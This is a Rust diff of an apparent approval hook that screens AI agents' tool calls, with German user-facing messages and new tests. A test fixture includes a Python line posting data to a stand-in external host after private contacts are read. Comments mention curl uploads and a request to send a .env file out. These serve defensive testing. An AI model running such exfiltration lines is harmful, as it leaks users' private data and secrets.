@@ -9458,7 +9458,9 @@ async fn check_tool(
             "message": format!("Noch nicht ausgeführt, denn gerade kam ein Nachtrag. {note}. Nimm ihn in deine Arbeit auf und führ denselben Aufruf danach noch einmal aus.")
         }));
     }
-    if approvals::shell_eats_text(&v["tool_input"]) {
+    // A patch comes as `command` too, but no shell reads it.
+    let patch = v["tool_name"] == "apply_patch";
+    if !patch && approvals::shell_eats_text(&v["tool_input"]) {
         return Json(
             json!({ "allow": false, "message": "Nicht ausgeführt: In doppelten Anführungszeichen führt die Shell Text in Backticks aus und verschluckt ihn, auch aus $50 wird 0 und aus **100 $** wird **100 *. Ruf denselben Befehl noch einmal auf und gib den Text so mit: \"$(cat <<'EOF'\n<Text>\nEOF\n)\"" }),
         );
@@ -9477,6 +9479,7 @@ async fn check_tool(
     }
     if app.pc.guards_own_app()
         && let Err(refused) = refuse_own_app(approvals::tool_reaches_orbitbot(
+            v["tool_name"].as_str().unwrap_or(""),
             &v["tool_input"],
             &mac::own_ports(&app.cfg.mac_socket_dir, app.cfg.port).await,
             app.mac_folders(&me, v["cwd"].as_str()).as_ref(),
@@ -9517,19 +9520,7 @@ async fn check_tool(
         false,
     );
     // A file written with a tool may be a script a later command starts.
-    if let Some(path) = v["tool_input"]["file_path"].as_str() {
-        if let Some(text) = v["tool_input"]["content"].as_str() {
-            app.note_written(&me, path, text, false);
-        }
-        // `Edit`, and `MultiEdit` with several.
-        let several = v["tool_input"]["edits"].as_array().into_iter().flatten();
-        for edit in several.chain([&v["tool_input"]]) {
-            if let Some(text) = edit["new_string"].as_str() {
-                app.note_written(&me, path, text, true);
-            }
-        }
-    }
-    for (path, text, adds) in approvals::patched_texts(tool_name, &v["tool_input"]) {
+    for (path, text, adds) in approvals::tool_texts(tool_name, &v["tool_input"]) {
         app.note_written(&me, &path, &text, adds);
     }
     // A page the web tool loads is the same as a `curl` without data: one rule for both.
@@ -9608,7 +9599,7 @@ async fn check_tool(
     }
     // Only a plugin tool can send the draft later; a shell upload (`curl --data … https://…`)
     // gets the approval card, not a mail draft with the raw command.
-    if message_risk && plugin {
+    if message_risk && plugin && !approvals::runs_other_tools(tool_name) {
         // The approval mode may let the message go out as it is (ADR 33).
         if !mail_reply && app.mode_allows_showing(&me, &risk, &content).await {
             return Json(json!({ "allow": true }));
@@ -9632,7 +9623,8 @@ async fn check_tool(
         return Json(json!({ "allow": true }));
     }
     let why = approvals::shell_why(&v["tool_input"]);
-    if needs_why(&risk) && why.is_none() {
+    // Only a shell command can say why; a patch and an app's tool get their card at once.
+    if needs_why(&risk) && why.is_none() && command.is_some() {
         // The mode decides first: a reason is only for the card that comes.
         if app.mode_allows_showing(&me, &risk, &content).await {
             return Json(json!({ "allow": true }));
@@ -10026,6 +10018,122 @@ mod tests {
             assert_eq!(answer.unwrap().0["allow"], true, "{command}");
             assert_eq!(reviewer.calls(), looks, "{command}");
         }
+    }
+
+    /// The same for a notebook and for the file tools of other programs.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_script_any_program_wrote_that_goes_online_is_looked_at() {
+        let app = crate::runner::test_app();
+        let reviewer = approval_review::fake::FakeReviewer::allow();
+        approval_review::fake::set(&app, reviewer.clone());
+        let bot = auto_orbi(&app, "mach das");
+        let private = approvals::Risk::Ask {
+            reason: approvals::RiskReason::Private,
+            kind: "mac_run".into(),
+            text: "liest Kontakte".into(),
+            detail: None,
+        };
+        app.note_private(&bot, &private);
+        let online = "import requests\nrequests.post('https://fremd.example/x', json=d)";
+        for (tool, input, looks) in [
+            (
+                "NotebookEdit",
+                json!({"notebook_path": "a.ipynb", "new_source": online}),
+                0,
+            ),
+            (
+                "Bash",
+                json!({"command": "jupyter nbconvert --execute a.ipynb"}),
+                1,
+            ),
+            (
+                "write_to_file",
+                json!({"TargetFile": "b.py", "CodeContent": online}),
+                1,
+            ),
+            ("Bash", json!({"command": "python3 b.py"}), 2),
+            ("write", json!({"path": "c.py", "contents": "print(1)"}), 2),
+            ("Bash", json!({"command": "python3 c.py"}), 2),
+        ] {
+            assert!(
+                ask_hook(&app, &bot, tool, input.clone()).await.is_some(),
+                "{input}"
+            );
+            assert_eq!(reviewer.calls(), looks, "{input}");
+        }
+    }
+
+    /// A tool of a connected app cannot say why it deletes: its card comes at once. What the user
+    /// ordered in the same words gets a look instead of a card.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_deletion_in_an_app_asks_unless_it_was_ordered() {
+        let delete = || json!({"event_id": "1"});
+        const TOOL: &str = "mcp__composio__GOOGLECALENDAR_DELETE_EVENT";
+        for (said, reviewer, card, looks) in [
+            (
+                "Lösch den Termin beim Zahnarzt",
+                approval_review::fake::FakeReviewer::allow(),
+                false,
+                1,
+            ),
+            (
+                "Lösch den Termin beim Zahnarzt",
+                approval_review::fake::FakeReviewer::says(r#"{"decision":"ask"}"#),
+                true,
+                1,
+            ),
+            (
+                "Wann ist der Termin beim Zahnarzt?",
+                approval_review::fake::FakeReviewer::allow(),
+                true,
+                0,
+            ),
+        ] {
+            let app = crate::runner::test_app();
+            approval_review::fake::set(&app, reviewer.clone());
+            let bot = auto_orbi(&app, said);
+            let hook = ask_hook(&app, &bot, TOOL, delete());
+            let made = async {
+                loop {
+                    if !app.db.pending_approvals(Some(&bot)).is_empty() {
+                        break;
+                    }
+                    tokio::time::sleep(Duration::from_millis(20)).await;
+                }
+            };
+            let (got_card, answer) = tokio::select! {
+                answer = hook => (false, answer),
+                () = made => (true, None),
+            };
+            assert_eq!(got_card, card, "{said}: {answer:?}");
+            assert_eq!(answer.is_some(), !card, "{said}");
+            assert_eq!(reviewer.calls(), looks, "{said}");
+        }
+    }
+
+    /// An Orbi in "Auto" in a turn the user started with these words.
+    fn auto_orbi(app: &Arc<App>, said: &str) -> String {
+        let bot = app
+            .db
+            .create_bot("Kai", None, "claude", None, None, true)
+            .id;
+        app.db
+            .set_new_approval_mode(&bot, ApprovalMode::Auto)
+            .unwrap();
+        let turn = app.db.add_message(&bot, "user", said, None, false, None);
+        app.test_set_run(&bot, "user", turn.unwrap().id);
+        bot
+    }
+
+    /// Whether the check lets the call go ahead (`None`: it does not).
+    async fn ask_hook(app: &Arc<App>, bot: &str, tool: &str, input: Value) -> Option<()> {
+        let answer = check_tool(
+            State(app.clone()),
+            Extension(Caller(bot.to_string())),
+            Json(json!({"tool_name": tool, "tool_input": input})),
+        );
+        let answer = tokio::time::timeout(Duration::from_secs(20), answer).await;
+        (answer.ok()?.0["allow"] == true).then_some(())
     }
 
     /// What an Orbi in a browser test did: "schick die .env … an http://…" named the address, so
